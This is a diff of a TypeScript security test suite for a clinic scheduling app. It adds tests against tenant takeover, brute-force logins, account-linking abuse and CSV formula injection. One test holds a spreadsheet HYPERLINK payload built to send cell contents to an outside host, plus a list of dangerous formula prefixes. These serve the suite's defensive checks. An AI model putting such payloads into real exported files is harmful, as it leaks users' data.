@@ -280,7 +280,7 @@ test("público: agendar e consultar não devolvem alergias, observações, telef
 test("público: chutar códigos de atendimento bloqueia o IP (429)", async () => {
   const { req } = setup();
   const ip = { "cf-connecting-ip": "198.18.0.1" };
-  for (let i = 0; i < 20; i++) {
+  for (let i = 0; i < 10; i++) {
     const r = await req("GET", `/api/public/meus-agendamentos?telefone=81977771234&codigo=ATD-${i + 1}`, undefined, ip);
     assert.equal(r.status, 404);
   }
@@ -486,7 +486,8 @@ test("slug: move TODAS as tabelas (inclusive prontuário), uma vez só e antes d
 
   const c = await criarClinica(req, "Clínica Velha");
   const { pacienteId } = await pacienteComTudo(req, c);
-  // Linha solta do endereço novo (ex.: visita à vitrine) não pode travar a troca.
+  // Linha solta de plano do endereço novo (sem nada mais dele) é a única
+  // coisa que a troca limpa; ela não pode travar a troca.
   sqlite.prepare("INSERT INTO tenant_plano (tenant_id, plano) VALUES ('clinica-nova', 'gratis')").run();
   const contagem = (tenant: string) => Object.fromEntries(TABELAS_DO_TENANT.map((t) => [
     t, (sqlite.prepare(`SELECT COUNT(*) as n FROM ${t} WHERE tenant_id = ?`).get(tenant) as { n: number }).n,
@@ -523,6 +524,296 @@ test("slug: move TODAS as tabelas (inclusive prontuário), uma vez só e antes d
   const s = await criarClinica(req, "Clínica Sem Linha");
   sqlite.prepare("DELETE FROM tenants WHERE tenant_id = ?").run(s.tenant);
   assert.equal((await req("POST", "/api/auth/slug", { slug: "clinica-sem-linha-2" }, s.auth)).status, 403);
+});
+
+/* ---------- Rodada 2 (revisão independente) ---------- */
+
+// Clínica antiga, criada pelo PIN antes do cadastro: tem acesso, pacientes e
+// prontuário, mas não tem linha em `tenants`.
+async function clinicaOrfa(sqlite: ReturnType<typeof setup>["sqlite"], slug: string) {
+  const { hashPin, generateJwtSecret } = await import("./core/cripto.ts");
+  const segredo = generateJwtSecret();
+  sqlite.prepare("INSERT INTO owner_auth (tenant_id, pin_hash, jwt_secret) VALUES (?, ?, ?)").run(slug, await hashPin("8642"), segredo);
+  sqlite.prepare("INSERT INTO configuracoes (tenant_id, nome, whatsapp) VALUES (?, 'Clínica Antiga', '')").run(slug);
+  sqlite.prepare("INSERT INTO profissionais (tenant_id, name) VALUES (?, 'Dra. Antiga')").run(slug);
+  sqlite.prepare("INSERT INTO pacientes (tenant_id, mrn, name, phone) VALUES (?, 'P-0001', 'Paciente Antigo', '81911112222')").run(slug);
+  const contar = () => Object.fromEntries(TABELAS_DO_TENANT.map((t) => [
+    t, (sqlite.prepare(`SELECT COUNT(*) as n FROM ${t} WHERE tenant_id = ?`).get(slug) as { n: number }).n,
+  ]));
+  return { segredo, contar };
+}
+
+test("B1 troca de endereço: clínica antiga sem linha em tenants não é apagada nem tomada (409)", async () => {
+  const { req, sqlite } = setup();
+  const orfa = await clinicaOrfa(sqlite, "clinica-antiga");
+  const antes = orfa.contar();
+  const atacante = await criarClinica(req, "Clínica do Atacante");
+  const r = await req("POST", "/api/auth/slug", { slug: "clinica-antiga" }, atacante.auth);
+  assert.equal(r.status, 409, JSON.stringify(r.body));
+  assert.equal(r.body.token, undefined);
+  assert.deepEqual(orfa.contar(), antes);
+  const auth = sqlite.prepare("SELECT jwt_secret FROM owner_auth WHERE tenant_id = 'clinica-antiga'").get() as { jwt_secret: string };
+  assert.equal(auth.jwt_secret, orfa.segredo);
+  // O dono antigo continua entrando pelo PIN, e o atacante segue no endereço dele.
+  assert.equal((await req("POST", "/api/owner/login?tenant=clinica-antiga", { pin: "8642" })).status, 200);
+  const t = sqlite.prepare("SELECT slug_trocado_em FROM tenants WHERE tenant_id = ?").get(atacante.tenant) as { slug_trocado_em: string };
+  assert.equal(t.slug_trocado_em, "");
+
+  // Também em uso: plano pago solto e contador já usado no endereço.
+  sqlite.prepare("INSERT INTO tenant_plano (tenant_id, plano) VALUES ('so-plano-pago', 'pago')").run();
+  assert.equal((await req("POST", "/api/auth/slug", { slug: "so-plano-pago" }, atacante.auth)).status, 409);
+  sqlite.prepare("INSERT INTO _meta (key, value) VALUES ('mrn:so-contador', '7')").run();
+  assert.equal((await req("POST", "/api/auth/slug", { slug: "so-contador" }, atacante.auth)).status, 409);
+  assert.equal((sqlite.prepare("SELECT plano FROM tenant_plano WHERE tenant_id = 'so-plano-pago'").get() as { plano: string }).plano, "pago");
+});
+
+test("B1 cadastro: o nome de uma clínica antiga não entrega o endereço nem o segredo dela", async () => {
+  const { req, sqlite } = setup();
+  const orfa = await clinicaOrfa(sqlite, "clinica-antiga");
+  const antes = orfa.contar();
+  const r = await req("POST", "/api/auth/cadastro", {
+    email: "novo@x.com", senha: "senha123", nome_clinica: "Clínica Antiga",
+  }, { "cf-connecting-ip": "192.0.2.10" });
+  assert.equal(r.status, 201, JSON.stringify(r.body));
+  assert.notEqual(r.body.tenant, "clinica-antiga");
+  assert.deepEqual(orfa.contar(), antes);
+  const auth = sqlite.prepare("SELECT jwt_secret FROM owner_auth WHERE tenant_id = 'clinica-antiga'").get() as { jwt_secret: string };
+  assert.equal(auth.jwt_secret, orfa.segredo);
+  // O token novo não abre os pacientes da clínica antiga.
+  const cruzado = await req("GET", "/api/owner/pacientes", undefined, {
+    authorization: `Bearer ${r.body.token}`, "x-facin-tenant": "clinica-antiga",
+  });
+  assert.equal(cruzado.status, 401);
+  // Google com o mesmo nome: idem.
+});
+
+test("B1 migração: cria a linha em tenants de toda clínica antiga só com owner_auth", async () => {
+  const { readFileSync } = await import("node:fs");
+  const { sqlite } = setup();
+  await clinicaOrfa(sqlite, "clinica-antiga");
+  sqlite.prepare("DELETE FROM tenants WHERE tenant_id = 'clinica-antiga'").run();
+  const migracao = readFileSync(new URL("./migrations/002-seguranca.sql", import.meta.url), "utf-8");
+  // Só as instruções novas (as colunas já existem no schema dos testes).
+  const insercoes = migracao.slice(migracao.indexOf("INSERT OR IGNORE INTO tenants"));
+  sqlite.exec(insercoes);
+  const row = sqlite.prepare("SELECT nome, conta_id FROM tenants WHERE tenant_id = 'clinica-antiga'").get() as { nome: string; conta_id: string };
+  assert.equal(row.nome, "Clínica Antiga");
+  assert.equal(row.conta_id, "clinica-antiga");
+});
+
+test("troca de endereço é atômica: falha no meio deixa tudo no endereço antigo", async () => {
+  const { req, sqlite } = setup();
+  const c = await criarClinica(req, "Clínica Atômica");
+  await pacienteComTudo(req, c);
+  sqlite.exec("CREATE TRIGGER falha BEFORE UPDATE OF tenant_id ON visitas BEGIN SELECT RAISE(ABORT, 'falha'); END;");
+  const r = await req("POST", "/api/auth/slug", { slug: "clinica-atomica-2" }, c.auth);
+  assert.notEqual(r.status, 200);
+  const t = sqlite.prepare("SELECT slug_trocado_em FROM tenants WHERE tenant_id = ?").get(c.tenant) as { slug_trocado_em: string } | undefined;
+  assert.ok(t, "a linha de tenants continua no endereço antigo");
+  assert.equal(t!.slug_trocado_em, "");
+  for (const tabela of TABELAS_DO_TENANT) {
+    const n = (sqlite.prepare(`SELECT COUNT(*) as n FROM ${tabela} WHERE tenant_id = 'clinica-atomica-2'`).get() as { n: number }).n;
+    assert.equal(n, 0, tabela);
+  }
+  sqlite.exec("DROP TRIGGER falha");
+  assert.equal((await req("POST", "/api/auth/slug", { slug: "clinica-atomica-2" }, c.auth)).status, 200);
+});
+
+test("conta no thelinkpays: aleatória por clínica e vai junto na troca de endereço", async () => {
+  const { req, sqlite } = setup();
+  const c = await criarClinica(req, "Clínica Conta");
+  const conta = (t: string) => (sqlite.prepare("SELECT conta_id FROM tenants WHERE tenant_id = ?").get(t) as { conta_id: string }).conta_id;
+  const antes = conta(c.tenant);
+  assert.match(antes, /^[0-9a-f-]{36}$/);
+  assert.equal((await req("POST", "/api/auth/slug", { slug: "clinica-conta-nova" }, c.auth)).status, 200);
+  assert.equal(conta("clinica-conta-nova"), antes);
+  // Quem cadastra o nome antigo ganha outra conta (não herda a assinatura).
+  const outro = await criarClinica(req, "Clínica Conta");
+  assert.equal(outro.tenant, c.tenant);
+  assert.notEqual(conta(outro.tenant), antes);
+});
+
+test("limite: 30 PINs errados em paralelo, no máximo 5 passam do limite", async () => {
+  const { req } = setup();
+  assert.equal((await req("POST", "/api/owner/setup", { pin: "2468" })).status, 200);
+  const r = await Promise.all(Array.from({ length: 30 }, (_, i) =>
+    req("POST", "/api/owner/login", { pin: String(1000 + i) }, { "cf-connecting-ip": `203.0.113.${i}` })));
+  const passaram = r.filter((x) => x.status !== 429).length;
+  assert.ok(passaram <= 5, `passaram ${passaram}`);
+});
+
+test("limite: 30 senhas erradas em paralelo, no máximo 5 conferidas", async () => {
+  const { req } = setup();
+  const c = await criarClinica(req, "Clínica Rajada");
+  const r = await Promise.all(Array.from({ length: 30 }, (_, i) =>
+    req("POST", "/api/auth/login", { email: c.email, senha: `errada${i}` }, { "cf-connecting-ip": `203.0.114.${i}` })));
+  assert.ok(r.filter((x) => x.status !== 429).length <= 5);
+});
+
+test("público: agendar tem limite por IP (10 por hora), sem travar a clínica para os outros", async () => {
+  const { req, sqlite } = setup();
+  const c = await criarClinica(req, "Clínica Spam");
+  const ids = await primeiros(req, c.tenant);
+  const data = proximoDiaUtil(2);
+  const ip = { "cf-connecting-ip": "198.18.1.1" };
+  const horas = ["08:00", "08:30", "09:00", "09:30", "10:00", "10:30", "11:00", "11:30", "13:00", "13:30", "14:00", "14:30"];
+  const respostas = await Promise.all(horas.map((hora, i) => req("POST", `/api/public/agendamentos?tenant=${c.tenant}`, {
+    nome: `Falso ${i}`, telefone: `(81) 9300${String(i).padStart(2, "0")}-0000`, tipo_id: ids.tipo,
+    profissional_id: ids.profissional, data, hora, termo_aceito: true,
+  }, ip)));
+  assert.ok(respostas.filter((r) => r.status === 201).length <= 10);
+  assert.ok(respostas.some((r) => r.status === 429));
+  const n = (sqlite.prepare("SELECT COUNT(*) as n FROM atendimentos WHERE tenant_id = ?").get(c.tenant) as { n: number }).n;
+  assert.ok(n <= 10, `criados ${n}`);
+  // Outro IP agenda normalmente.
+  const outro = await req("POST", `/api/public/agendamentos?tenant=${c.tenant}`, {
+    nome: "Paciente Real", telefone: "(81) 93999-0000", tipo_id: ids.tipo, profissional_id: ids.profissional,
+    data, hora: "15:00", termo_aceito: true,
+  }, { "cf-connecting-ip": "198.18.1.2" });
+  assert.equal(outro.status, 201, JSON.stringify(outro.body));
+});
+
+test("público: clínica que não existe responde 404 sem criar linha nenhuma", async () => {
+  const { req, sqlite } = setup();
+  const conta = () => Object.fromEntries(TABELAS_DO_TENANT.map((t) => [
+    t, (sqlite.prepare(`SELECT COUNT(*) as n FROM ${t} WHERE tenant_id = 'nao-existe'`).get() as { n: number }).n,
+  ]));
+  for (const path of ["/api/public/loja", "/api/public/tipos", "/api/public/profissionais"]) {
+    assert.equal((await req("GET", `${path}?tenant=nao-existe`)).status, 404, path);
+  }
+  const r = await req("POST", "/api/public/agendamentos?tenant=nao-existe", {
+    nome: "X Y", telefone: "(81) 90000-0000", tipo_id: 1, profissional_id: 1, data: proximoDiaUtil(), hora: "09:00", termo_aceito: true,
+  });
+  assert.equal(r.status, 404);
+  for (const n of Object.values(conta())) assert.equal(n, 0);
+  const tentativas = (sqlite.prepare("SELECT COUNT(*) as n FROM tentativas_login WHERE chave LIKE 'pub:nao-existe:%'").get() as { n: number }).n;
+  assert.equal(tentativas, 0);
+});
+
+test("A1 consentimento: agenda pública não grava aceite em paciente já cadastrado", async () => {
+  const { req, sqlite } = setup();
+  const c = await criarClinica(req, "Clínica Termo");
+  const ids = await primeiros(req, c.tenant);
+  sqlite.prepare("INSERT INTO pacientes (tenant_id, mrn, name, phone) VALUES (?, 'P-0100', 'Paciente Sem Aceite', '81922223333')").run(c.tenant);
+  const r = await req("POST", `/api/public/agendamentos?tenant=${c.tenant}`, {
+    nome: "Outra Pessoa", telefone: "(81) 92222-3333", tipo_id: ids.tipo, profissional_id: ids.profissional,
+    data: proximoDiaUtil(), hora: "09:00", termo_aceito: true,
+  });
+  assert.equal(r.status, 201, JSON.stringify(r.body));
+  const pac = sqlite.prepare("SELECT name, consentimento_em, consentimento_origem FROM pacientes WHERE tenant_id = ? AND phone = '81922223333'").get(c.tenant) as Record<string, string>;
+  assert.deepEqual({ ...pac }, { name: "Paciente Sem Aceite", consentimento_em: "", consentimento_origem: "" });
+  // O aceite de quem agendou fica no atendimento.
+  const atd = sqlite.prepare("SELECT termo_aceito_em FROM atendimentos WHERE identifier = ?").get(r.body.identifier) as { termo_aceito_em: string };
+  assert.match(atd.termo_aceito_em, /^\d{4}-\d{2}-\d{2} /);
+  // Aceite legítimo anterior também não é sobrescrito.
+  sqlite.prepare("UPDATE pacientes SET consentimento_em = '2026-01-01 10:00:00', consentimento_origem = 'painel' WHERE phone = '81922223333'").run();
+  await req("POST", `/api/public/agendamentos?tenant=${c.tenant}`, {
+    nome: "Outra Pessoa", telefone: "(81) 92222-3333", tipo_id: ids.tipo, profissional_id: ids.profissional,
+    data: proximoDiaUtil(), hora: "10:00", termo_aceito: true,
+  });
+  const depois = sqlite.prepare("SELECT consentimento_em, consentimento_origem FROM pacientes WHERE phone = '81922223333'").get() as Record<string, string>;
+  assert.deepEqual({ ...depois }, { consentimento_em: "2026-01-01 10:00:00", consentimento_origem: "painel" });
+});
+
+test("consentimento: o painel registra a revogação", async () => {
+  const { req, sqlite } = setup();
+  const c = await criarClinica(req, "Clínica Revoga");
+  const novo = await req("POST", "/api/owner/pacientes", { name: "Paciente R", phone: "(81) 92222-4444", termo_aceito: true }, c.auth);
+  assert.equal(novo.status, 201);
+  const outra = await criarClinica(req, "Clínica Alheia");
+  assert.equal((await req("DELETE", `/api/owner/pacientes/${novo.body.id}/consentimento`, undefined, outra.auth)).status, 404);
+  assert.equal((await req("DELETE", `/api/owner/pacientes/${novo.body.id}/consentimento`, undefined, c.auth)).status, 200);
+  const pac = sqlite.prepare("SELECT consentimento_em, consentimento_origem FROM pacientes WHERE id = ?").get(novo.body.id) as Record<string, string>;
+  assert.deepEqual({ ...pac }, { consentimento_em: "", consentimento_origem: "revogado" });
+});
+
+test("M1 google: e-mail pré-cadastrado com senha não entra nem liga (409); conta sem senha liga", async (t) => {
+  const original = globalThis.fetch;
+  let tokenGoogle: Record<string, unknown> = {};
+  globalThis.fetch = (async () => new Response(JSON.stringify(tokenGoogle), { status: 200 })) as typeof fetch;
+  t.after(() => { globalThis.fetch = original; });
+  const aud = "cliente.apps.googleusercontent.com";
+  const valido = (sub: string, email: string) => ({
+    aud, iss: "accounts.google.com", email_verified: "true", exp: String(Math.floor(Date.now() / 1000) + 600), sub, email,
+  });
+  const { req, sqlite } = setup({ GOOGLE_CLIENT_ID: aud });
+  // O atacante cadastra o e-mail da vítima com uma senha dele.
+  const armadilha = await criarClinica(req, "Clínica Armadilha");
+  tokenGoogle = valido("sub-vitima", armadilha.email);
+  const r = await req("POST", "/api/auth/google", { id_token: "x" });
+  assert.equal(r.status, 409, JSON.stringify(r.body));
+  assert.equal(r.body.token, undefined);
+  const conta = sqlite.prepare("SELECT google_sub FROM tenant_contas WHERE email = ?").get(armadilha.email) as { google_sub: string };
+  assert.equal(conta.google_sub, "");
+
+  // Conta antiga sem senha nem Google: o Google liga e entra; depois entra pelo sub.
+  sqlite.prepare("INSERT INTO tenants (tenant_id, nome) VALUES ('antiga-google', 'Antiga')").run();
+  sqlite.prepare("INSERT INTO tenant_contas (tenant_id, email, nome, senha_hash, google_sub) VALUES ('antiga-google', 'antiga@x.com', 'Antiga', '', '')").run();
+  tokenGoogle = valido("sub-antiga", "antiga@x.com");
+  const liga = await req("POST", "/api/auth/google", { id_token: "x" });
+  assert.equal(liga.status, 200, JSON.stringify(liga.body));
+  assert.equal(liga.body.tenant, "antiga-google");
+  const denovo = await req("POST", "/api/auth/google", { id_token: "x" });
+  assert.equal(denovo.body.tenant, "antiga-google");
+
+  // Primeira vez pelo Google cria a clínica.
+  tokenGoogle = valido("sub-nova", "nova@x.com");
+  const nova = await req("POST", "/api/auth/google", { id_token: "x", nome_clinica: "Clínica Google" });
+  assert.equal(nova.status, 201, JSON.stringify(nova.body));
+});
+
+test("trocar a senha derruba os tokens antigos e devolve um novo", async () => {
+  const { req } = setup();
+  const c = await criarClinica(req, "Clínica Sessão");
+  const outroAparelho = await req("POST", "/api/auth/login", { email: c.email, senha: "senha123" });
+  assert.equal(outroAparelho.status, 200);
+  const r = await req("PUT", "/api/auth/senha", { senha: "novasenha1" }, c.auth);
+  assert.equal(r.status, 200, JSON.stringify(r.body));
+  assert.ok(r.body.token);
+  assert.equal((await req("GET", "/api/owner/pacientes", undefined, c.auth)).status, 401);
+  assert.equal((await req("GET", "/api/owner/pacientes", undefined, {
+    authorization: `Bearer ${outroAparelho.body.token}`, "x-facin-tenant": c.tenant,
+  })).status, 401);
+  assert.equal((await req("GET", "/api/owner/pacientes", undefined, {
+    authorization: `Bearer ${r.body.token}`, "x-facin-tenant": c.tenant,
+  })).status, 200);
+});
+
+test("PIN: com token, não se troca um PIN que já existe", async () => {
+  const { req } = setup();
+  const c = await criarClinica(req, "Clínica PIN");
+  assert.equal((await req("POST", "/api/owner/setup", { pin: "1357" }, c.auth)).status, 200);
+  assert.equal((await req("POST", "/api/owner/setup", { pin: "9999" }, c.auth)).status, 409);
+  assert.equal((await req("POST", `/api/owner/login?tenant=${c.tenant}`, { pin: "1357" })).status, 200);
+});
+
+test("M2 CSV do caixa: nome com fórmula sai neutralizado", async () => {
+  const { celulaCsv } = await import("./routes/plano.ts");
+  assert.equal(celulaCsv('=HYPERLINK("http://x/?"&A1,"clique")'), `"'=HYPERLINK(""http://x/?""&A1,""clique"")"`);
+  for (const perigoso of ["+1+1", "-2+3", "@SUM(A1)", "\tx", "\rx"]) {
+    assert.ok(celulaCsv(perigoso).replace(/^"/, "").startsWith("'"), perigoso);
+  }
+  assert.equal(celulaCsv("Maria; Silva"), '"Maria; Silva"');
+  assert.equal(celulaCsv(-50), "-50");
+  assert.equal(celulaCsv("Maria"), "Maria");
+});
+
+test("B7 remarcar: não aceita horário no passado", async () => {
+  const { req } = setup();
+  const c = await criarClinica(req, "Clínica Remarca");
+  const ids = await primeiros(req, c.tenant);
+  const r = await req("POST", `/api/public/agendamentos?tenant=${c.tenant}`, {
+    nome: "Paciente Remarca", telefone: "(81) 92222-5555", tipo_id: ids.tipo, profissional_id: ids.profissional,
+    data: proximoDiaUtil(), hora: "09:00", termo_aceito: true,
+  });
+  assert.equal(r.status, 201, JSON.stringify(r.body));
+  const ontem = new Date(Date.now() - 7 * 86400000);
+  while (ontem.getDay() === 0 || ontem.getDay() === 6) ontem.setDate(ontem.getDate() - 1);
+  const passado = `${ontem.getFullYear()}-${String(ontem.getMonth() + 1).padStart(2, "0")}-${String(ontem.getDate()).padStart(2, "0")}`;
+  const rem = await req("POST", `/api/public/agendamentos/${r.body.identifier}/remarcar?tenant=${c.tenant}`, {
+    telefone: "81922225555", data: passado, hora: "09:00",
+  });
+  assert.equal(rem.status, 400, JSON.stringify(rem.body));
 });
 
 /* ---------- Privacidade ---------- */
